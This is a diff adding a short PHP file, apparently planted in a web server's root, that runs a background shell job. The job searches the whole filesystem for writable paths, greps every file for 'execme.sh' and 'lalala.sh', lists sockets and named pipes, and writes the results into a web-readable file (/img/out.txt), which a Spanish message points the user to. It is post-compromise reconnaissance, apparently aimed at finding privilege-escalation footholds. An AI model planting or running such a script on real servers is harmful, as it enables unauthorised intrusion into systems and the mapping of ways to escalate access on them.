@@ -1,0 +1,13 @@
+<?php
+shell_exec("nohup bash -c '
+{
+echo === find writable ===;
+timeout 60 find / -xdev -writable -not -path \"/proc/*\" 2>/dev/null | grep -vE \"^/(tmp|var/www/html/img|var/lib/php/sessions)(/|\$)\";
+echo === grep execme/lalala ===;
+timeout 60 grep -RIn \"execme\\.sh\\|lalala\\.sh\" / 2>/dev/null | grep -v \"^Binary\";
+echo === sockets/pipes ===;
+timeout 30 find / -xdev \\( -type s -o -type p \\) -not -path \"/proc/*\" 2>/dev/null -exec ls -la {} \\;
+} > /var/www/html/img/out.txt 2>&1
+' > /dev/null 2>&1 &");
+echo "Lanzado en background. Espera ~1-2 min y consulta /img/out.txt\n";
+?>
